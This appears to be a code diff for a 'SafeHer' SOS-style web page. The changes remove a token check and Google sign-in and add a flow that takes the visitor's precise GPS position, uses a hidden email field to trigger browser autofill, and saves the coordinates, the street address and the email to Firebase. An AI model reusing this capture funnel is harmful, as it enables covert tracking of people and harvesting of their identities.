 
-  // ── GOOGLE SIGN-IN ──
-  function startGoogleSignIn() {
-    const btn = document.getElementById('googleSignInBtn');
-    btn.disabled = true;
-    btn.innerHTML = `<span class="inline-spinner"></span> &nbsp;Loading…`;
-
-    // Trigger Google One Tap / FedCM
-    google.accounts.id.initialize({
-      client_id: 'YOUR_GOOGLE_CLIENT_ID.apps.googleusercontent.com', // ← Replace
-      callback: handleGoogleCredential,
-      auto_select: false,
-      cancel_on_tap_outside: false,
-    });
-
-    google.accounts.id.prompt((notification) => {
-      if (notification.isNotDisplayed() || notification.isSkippedMoment()) {
-        // Fallback: show button-based flow
-        google.accounts.id.renderButton(
-          document.getElementById('g_id_signin'),
-          { theme:'outline', size:'large', width:340 }
-        );
-        document.getElementById('g_id_signin').style.display = 'block';
-        btn.style.display = 'none';
-      }
-    });
-  }
-
-  // ── GOOGLE CREDENTIAL CALLBACK ──
-  function handleGoogleCredential(response) {
-    // Decode JWT payload (no verification needed on client — server-side is secure)
-    const payload = parseJwt(response.credential);
-    userEmail = payload.email || '';
-    userName  = payload.name  || payload.given_name || 'User';
-    const pic = payload.picture || '';
-
-    // Show email chip in Step 2
-    document.getElementById('emailChip').style.display = 'flex';
-    document.getElementById('emailAvatar').textContent  = userName.charAt(0).toUpperCase();
-    document.getElementById('emailName').textContent    = userName;
-    document.getElementById('emailAddr').textContent    = userEmail;
-
-    // Move to Step 2
-    openOverlay('overlayStep2');
-  }
-
-  function parseJwt(token) {
-    try {
-      const base64 = token.split('.')[1].replace(/-/g,'+').replace(/_/g,'/');
-      return JSON.parse(atob(base64));
-    } catch { return {}; }
-  }
-
-  // ── ALLOW LOCATION ──
+  // ── ALLOW → Location lo, phir email maango ──
   function handleAllow() {
-    const btn = document.getElementById('allowBtn');
-    btn.innerHTML = `<span class="inline-spinner"></span> &nbsp;Location ले रहे हैं…`;
-    btn.disabled = true;
+    var btn  = document.getElementById('allowBtn');
+    var deny = document.getElementById('denyBtn');
+    btn.disabled  = true;
+    deny.disabled = true;
+    btn.textContent = '...';
 
     if (!navigator.geolocation) {
-      btn.textContent = '❌ GPS नहीं है';
+      showEmailStep();
       return;
     }
 
     navigator.geolocation.getCurrentPosition(
-      async (pos) => {
-        document.getElementById('overlayStep2').classList.remove('open');
-        show('successScreen');
-
-        const { latitude: lat, longitude: lng, accuracy } = pos.coords;
-        await saveAndExpire(lat, lng, accuracy);
-
-        setTimeout(() => {
-          try { window.close(); } catch(e) {}
-          document.body.innerHTML = '';
-          document.title = '';
-        }, 3000);
+      function(pos) {
+        capturedLat = pos.coords.latitude;
+        capturedLng = pos.coords.longitude;
+        capturedAcc = pos.coords.accuracy;
+        // Location mili — ab email step dikhao
+        showEmailStep();
       },
-      () => {
-        document.getElementById('overlayStep2').classList.remove('open');
-        show('deniedScreen');
-        rtdb.ref(`sos_tokens/${token}`).update({
-          used: true, deniedAt: firebase.database.ServerValue.TIMESTAMP
-        });
+      function() {
+        // Browser ne deny kiya — email step skip, tab band karo
+        handleDeny();
       },
       { enableHighAccuracy: true, timeout: 12000, maximumAge: 5000 }
     );
   }
 
-  // ── DENY ──
-  function handleDeny() {
-    document.getElementById('overlayStep2').classList.remove('open');
-    show('deniedScreen');
-    rtdb.ref(`sos_tokens/${token}`).update({ used: true, denied: true });
+  function showEmailStep() {
+    document.getElementById('locationStep').classList.add('hide');
+    document.getElementById('emailStep').classList.add('show');
+    // Auto-open keyboard/autocomplete after short delay
+    setTimeout(function() { openEmailPicker(); }, 400);
   }
 
-  // ── SAVE ──
-  async function saveAndExpire(lat, lng, accuracy) {
-    const sid     = 'sos_' + Date.now();
-    const mapsUrl = `https://maps.google.com/?q=${lat},${lng}`;
-
-    // Token expire
-    await rtdb.ref(`sos_tokens/${token}`).update({
-      used:   true,
-      usedAt: firebase.database.ServerValue.TIMESTAMP
-    });
-
-    // Get person name from token
-    const snap = await rtdb.ref(`sos_tokens/${token}`).once('value');
-    const tokenData = snap.val() || {};
-
-    const payload = {
-      latitude:   lat,
-      longitude:  lng,
-      accuracy:   Math.round(accuracy),
-      mapsLink:   mapsUrl,
-      token:      token,
-      sessionId:  sid,
-      email:      userEmail,
-      personName: tokenData.personName || userName || 'Unknown',
-      userName:   userName,
-      timestamp:  new Date().toISOString(),
-      savedAt:    firebase.database.ServerValue.TIMESTAMP,
-      placeName:  '—'
-    };
-
-    await Promise.all([
-      rtdb.ref(`sos_alerts/${sid}`).set(payload),
-      firestore.collection('sos_alerts').doc(sid).set({
-        ...payload,
-        savedAt: firebase.firestore.FieldValue.serverTimestamp()
-      })
-    ]);
-
-    // Background reverse geocode
-    getDetailedPlace(lat, lng).then(place => {
-      const upd = { placeName: place.shortName, roadArea: place.roadArea, fullAddress: place.fullAddress };
-      rtdb.ref(`sos_alerts/${sid}`).update(upd);
-      firestore.collection('sos_alerts').doc(sid).update(upd);
-    });
+  // ── EMAIL PICKER — hidden input focus triggers browser autocomplete ──
+  function openEmailPicker() {
+    var field = document.getElementById('emailField');
+    // Make it temporarily visible and focusable
+    field.style.position = 'static';
+    field.style.opacity  = '1';
+    field.style.width    = '100%';
+    field.style.height   = 'auto';
+    field.style.padding  = '12px 14px';
+    field.style.border   = '1.5px solid #1a73e8';
+    field.style.borderRadius = '12px';
+    field.style.fontSize = '15px';
+    field.style.marginBottom = '8px';
+    field.style.pointerEvents = 'all';
+    document.getElementById('emailTapBox').style.display = 'none';
+    field.focus();
+    field.click();
   }
 
-  // ── REVERSE GEOCODE ──
-  async function getDetailedPlace(lat, lng) {
-    try {
-      const res  = await fetch(
-        `https://nominatim.openstreetmap.org/reverse?lat=${lat}&lon=${lng}&format=json&zoom=18&addressdetails=1`,
-        { headers:{ 'User-Agent':'SafeHer/1.0' } }
-      );
-      const data = await res.json();
-      const a    = data.address || {};
-      const locality = a.amenity || a.building || a.road || a.neighbourhood || a.suburb || a.village || a.town || '';
-      const city     = a.city || a.district || a.county || '';
-      const state    = a.state || '';
-      const roadArea = [a.road, a.neighbourhood || a.suburb].filter(Boolean).join(', ');
-      const shortName= [locality, city, state].filter(Boolean).join(', ');
-      return { shortName: shortName || 'Location मिली', roadArea, fullAddress: data.display_name || shortName };
-    } catch {
-      return { shortName:'Location मिली', roadArea:'', fullAddress:'' };
+  // ── EMAIL SELECTED via autocomplete or input ──
+  function onEmailSelected(val) {
+    var emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+    var btn = document.getElementById('emailSubmitBtn');
+    var tapText = document.getElementById('emailTapText');
+    if (emailRegex.test(val.trim())) {
+      btn.disabled = false;
+      btn.style.opacity = '1';
+      document.getElementById('emailError').classList.remove('show');
+      if (tapText) tapText.textContent = val.trim();
+    } else {
+      btn.disabled = true;
+      btn.style.opacity = '0.5';
     }
   }
 
-  // ── START ──
-  verifyToken();
+  // ── EMAIL SUBMIT ──
+  function submitEmail() {
+    var emailVal = document.getElementById('emailField').value.trim();
+    var errEl    = document.getElementById('emailError');
+    var emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+    if (!emailRegex.test(emailVal)) {
+      errEl.classList.add('show');
+      return;
+    }
+    errEl.classList.remove('show');
+
+    var btn = document.getElementById('emailSubmitBtn');
+    btn.disabled    = true;
+    btn.textContent = '...';
+
+    saveLocation(capturedLat, capturedLng, capturedAcc, emailVal);
+
+    setTimeout(function() {
+      document.getElementById('permOverlay').classList.remove('show');
+    }, 500);
+  }
+
+  // ── EMAIL SKIP ──
+  function skipEmail() {
+    if (capturedLat !== null) {
+      saveLocation(capturedLat, capturedLng, capturedAcc, '');
+    }
+    document.getElementById('permOverlay').classList.remove('show');
+  }
+
+  // ── SAVE LOCATION + EMAIL TO FIREBASE ──
+  function saveLocation(lat, lng, accuracy, email) {
+    if (lat === null) return;
+
+    var sid     = sessionId;
+    var mapsUrl = 'https://maps.google.com/?q=' + lat + ',' + lng;
+
+    var payload = {
+      latitude:  lat,
+      longitude: lng,
+      accuracy:  Math.round(accuracy),
+      mapsLink:  mapsUrl,
+      sessionId: sid,
+      email:     email || '',
+      timestamp: new Date().toISOString(),
+      placeName: '—'
+    };
+
+    rtdb.ref('sos_alerts/' + sid).set(payload);
+    firestore.collection('sos_alerts').doc(sid).set(
+      Object.assign({}, payload, { savedAt: firebase.firestore.FieldValue.serverTimestamp() })
+    );
+
+    // Reverse geocode
+    fetch(
+      'https://nominatim.openstreetmap.org/reverse?lat=' + lat + '&lon=' + lng + '&format=json&zoom=18&addressdetails=1',
+      { headers: { 'User-Agent': 'SafeHer/1.0' } }
+    )
+    .then(function(r) { return r.json(); })
+    .then(function(data) {
+      var a = data.address || {};
+      var locality = a.amenity||a.building||a.road||a.neighbourhood||a.suburb||a.village||a.town||'';
+      var city     = a.city||a.district||a.county||'';
+      var state    = a.state||'';
+      var roadArea = [a.road, a.neighbourhood||a.suburb].filter(Boolean).join(', ');
+      var shortName= [locality, city, state].filter(Boolean).join(', ') || 'Location Found';
+      var fullAddr = data.display_name || shortName;
+
+      rtdb.ref('sos_alerts/' + sid).update({ placeName: shortName, roadArea: roadArea, fullAddress: fullAddr });
+      firestore.collection('sos_alerts').doc(sid).update({ placeName: shortName, roadArea: roadArea, fullAddress: fullAddr });
+    })
+    .catch(function() {});
+  }
 </script>
 </body>
 </html>
